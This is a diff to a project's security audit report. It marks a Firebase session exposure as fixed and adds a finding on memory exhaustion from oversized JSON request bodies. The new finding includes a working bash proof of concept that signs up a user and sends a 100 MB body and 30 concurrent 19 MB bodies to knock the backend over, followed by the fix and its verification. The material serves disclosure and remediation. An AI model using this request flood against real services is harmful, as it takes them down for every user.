@@ -36,10 +36,11 @@ The severity is our rating of the risk for this application, with the same level
 | ID | Title | Severity | Status | Vulnerable | Fixed |
 | --- | --- | --- | --- | --- | --- |
 | [F-01](#f-01-error-responses-disclose-framework-internals) | Error responses disclose framework internals | Low | Fixed in #13 | `audit/F-01-vulnerable` (`3f10685`) | `audit/F-01-fixed` (`c8d799d`) |
-| [F-02](#f-02-the-firebase-session-is-readable-from-the-run-worker) | The Firebase session is readable from the Run worker | Medium, High once Run exists | Open (fix requested in #28) | `audit/F-02-vulnerable` (`0f25014`) | — |
+| [F-02](#f-02-the-firebase-session-is-readable-from-the-run-worker) | The Firebase session is readable from the Run worker | Medium, High once Run exists | Fixed in #76 | `audit/F-02-vulnerable` (`0f25014`) | `audit/F-02-fixed` (`24ee851`) |
 | [F-03](#f-03-the-admin-bootstrap-adopts-a-strangers-account) | The admin bootstrap adopts a stranger's account | High | Fixed in #65 | `audit/F-03-vulnerable` (`50a43a4`) | `audit/F-03-fixed` (`5eb463a`) |
 | [F-04](#f-04-the-development-database-is-open-to-the-network) | The development database is open to the network | Medium | Fixed in #66 | `audit/F-04-vulnerable` (`50a43a4`) | `audit/F-04-fixed` (`2798712`) |
 | [F-05](#f-05-the-profile-claims-of-a-token-are-not-validated) | The profile claims of a token are not validated | Low | Fixed in #67 | `audit/F-05-vulnerable` (`50a43a4`) | `audit/F-05-fixed` (`75d4248`) |
+| [F-06](#f-06-a-large-request-body-can-stop-the-backend) | A large request body can stop the backend | Medium | Fixed in #81 | `audit/F-06-vulnerable` (`a1661ab`) | `audit/F-06-fixed` (`609da0a`) |
 
 ## F-01: Error responses disclose framework internals
 
@@ -143,7 +144,7 @@ Content-Type: text/html;charset=utf-8
 | Affected | Frontend sign in: `getFirebaseAuth` in `frontend/src/auth/firebase.ts` |
 | Found | Check of the branch of #28, before its pull request |
 | Vulnerable | `audit/F-02-vulnerable` → `0f25014` |
-| Fixed | — |
+| Fixed | `audit/F-02-fixed` → `24ee851`, the merge of #76 |
 
 ### Description
 
@@ -190,7 +191,7 @@ The whole chain was also reproduced locally, against the emulator:
 
 ### Fix
 
-As decided in the spike, in `frontend/src/auth/firebase.ts`:
+#76 creates Firebase Auth as decided in the spike, in `frontend/src/auth/firebase.ts`:
 
 ```ts
 const instance = initializeAuth(app, { persistence: browserLocalPersistence })
@@ -202,7 +203,7 @@ The session then stays in `localStorage`, which workers cannot access. A script 
 
 On `audit/F-02-fixed`, after a sign in with a new browser profile, the same snippet prints `The worker reads: no session`, and the user is still signed in after a reload. A browser that signed in before the fix can keep the old session in IndexedDB: clear the site data first.
 
-The fix above was tried locally on `0f25014` with this result; lint, the 74 frontend tests and the build pass.
+Checked on 29 December 2026 on `a4f52fa`, the last commit of #76 that changes code, with the real backend and the emulator. `firebase.test.ts` checks the setting.
 
 ## F-03: The admin bootstrap adopts a stranger's account
 
@@ -435,3 +436,82 @@ Checked on 28 December 2026 on `audit/F-05-fixed`, with the same commands:
 ```
 
 `UserSyncServiceTest` covers the length and the control characters, `UserAuthorizationFilterTest` the database error.
+
+## F-06: A large request body can stop the backend
+
+| | |
+| --- | --- |
+| Severity | Medium |
+| CWE | [CWE-770](https://cwe.mitre.org/data/definitions/770.html) Allocation of Resources Without Limits or Throttling |
+| CVSS 3.1 | 6.5, `AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` |
+| Affected | Every endpoint that reads a JSON body, for example `POST /api/v1/submissions` |
+| Found | Comparison of `main` at `a1661ab` with the OWASP ASVS, 29 December 2026 |
+| Vulnerable | `audit/F-06-vulnerable` → `a1661ab` |
+| Fixed | `audit/F-06-fixed` → `609da0a`, the merge of #81 |
+
+### Description
+
+Tomcat limits the size of form data, but not of a JSON body. In `a1661ab` the backend reads the whole body into memory and only then checks it. `POST /submissions` refuses code over 8 KB, but by then a body of 100 MB is already in memory. The limit of submissions per minute does not help either, because it is checked even later.
+
+A request without a token is refused before its body is read, so the attacker needs an account. Sign-up is open.
+
+### Impact
+
+One user with one computer can use up the memory of the backend. The other requests then fail too, and the backend can stop answering for everybody until somebody starts it again. No data is read or changed.
+
+### Proof of concept
+
+On `audit/F-06-vulnerable`, with `.env` copied from `.env.example`. The backend gets a heap of 300 MB, because the free hosting plans have little memory; with a larger heap it takes more requests. Start each command in its own terminal (bash):
+
+```bash
+just infra
+just auth-emulator
+JAVA_TOOL_OPTIONS=-Xmx300m just dev-backend
+```
+
+In another terminal, in an empty folder, create a user, send one body of 100 MB, then 30 of 19 MB at the same time:
+
+```bash
+auth() { curl -s "http://127.0.0.1:9099/identitytoolkit.googleapis.com/v1/accounts:$1?key=demo" -H 'Content-Type: application/json' -d "$2"; }
+field() { node -pe "JSON.parse(require('fs').readFileSync(0)).$1"; }
+token=$(auth signUp "{\"email\":\"user$RANDOM@example.com\",\"password\":\"fictitious-1\",\"displayName\":\"Test\",\"returnSecureToken\":true}" | field idToken)
+
+body() { printf '{"problemSlug":"x","language":"PYTHON","code":"'; head -c "$1" /dev/zero | tr '\0' a; printf '"}'; }
+submit() { curl -s -m 60 -w '\n%{http_code}\n' http://localhost:8080/api/v1/submissions -H "Authorization: Bearer $token" -H 'Content-Type: application/json' --data-binary @"$1"; }
+
+body 100000000 > one.json
+body 19000000 > many.json
+submit one.json
+for i in $(seq 30); do submit many.json | tail -n 1 >> codes.txt & done; wait
+sort codes.txt | uniq -c
+curl -s -m 10 -o /dev/null -w '%{http_code}\n' http://localhost:8080/healthz
+```
+
+Observed on 31 December 2026:
+
+```text
+{"detail":"An unexpected error occurred","status":500,"title":"Internal server error","type":"https://kodeling/errors/internal"}
+500
+      4 400
+     26 500
+000
+```
+
+`000` means that `/healthz` did not answer in 10 seconds. The log of the backend shows `java.lang.OutOfMemoryError: Java heap space`. The first request failed every time. After the 30 requests, the backend stopped answering in two of four runs, each from a clean start; in the other two it recovered.
+
+### Fix
+
+#81 adds `RequestBodyLimitFilter`, which refuses a body over 256 KB with a `413`. If the request declares its length, the body is not read at all. A chunked body has no declared length, so it is counted while it is read. 256 KB leaves room for the largest code an admin can allow (16 KB), even if JSON escapes every character.
+
+### Verification
+
+Checked on 31 December 2026 on `audit/F-06-fixed`, with the same commands:
+
+```text
+{"detail":"The request body is too large","status":413,"title":"Request too large","type":"https://kodeling/errors/request-too-large"}
+413
+     30 413
+200
+```
+
+`RequestBodyLimitFilterTest` covers a body of exactly 256 KB, a larger one and a larger one of unknown length.
